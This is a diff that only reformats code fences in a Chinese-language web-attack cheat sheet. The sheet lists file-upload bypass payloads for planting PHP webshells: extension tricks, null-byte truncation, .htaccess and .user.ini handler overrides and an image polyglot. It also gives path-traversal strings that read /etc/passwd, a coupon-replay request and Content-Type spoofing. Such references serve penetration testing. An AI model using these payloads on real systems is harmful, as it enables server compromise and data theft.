@@ -11,7 +11,7 @@ filename: shell.php
 
 ### 扩展名绕过
 
-```
+```text
 shell.php
 shell.php3
 shell.php4
@@ -22,7 +22,7 @@ shell.phar
 
 ### 双扩展名
 
-```
+```text
 shell.jpg.php
 shell.php.jpg
 shell.jpg.php.jpg
@@ -30,14 +30,14 @@ shell.jpg.php.jpg
 
 ### 00截断
 
-```
+```text
 shell.php%00.jpg
 shell.php .jpg
 ```
 
 ### .htaccess利用
 
-```
+```text
 AddType application/x-httpd-php .jpg
 <FilesMatch "jpg">
 SetHandler application/x-httpd-php
@@ -46,7 +46,7 @@ SetHandler application/x-httpd-php
 
 ### .user.ini利用
 
-```
+```text
 auto_prepend_file=shell.jpg
 auto_append_file=shell.jpg
 ```
@@ -63,7 +63,7 @@ copy 1.jpg /b + shell.php /b shell.jpg
 
 ### 路径遍历
 
-```
+```text
 /download?file=../../etc/passwd
 /download?file=....//....//....//etc/passwd
 /download?file=%2e%2e%2f%2e%2e%2fetc%2fpasswd
@@ -71,7 +71,7 @@ copy 1.jpg /b + shell.php /b shell.jpg
 
 ### 绕过
 
-```
+```text
 /download?file=....//....//etc/passwd
 /download?file=..%252f..%252f..%252fetc/passwd
 ```
@@ -82,7 +82,7 @@ copy 1.jpg /b + shell.php /b shell.jpg
 
 ### 多次兑换
 
-```
+```text
 # 1次兑换请求
 POST /redeem
 {code: "COUPON123"}
@@ -107,7 +107,7 @@ POST /redeem
 
 ## 5. MIME类型绕过
 
-```
+```text
 Content-Type: image/png
 -> 改为: image/jpeg, application/octet-stream
 ```
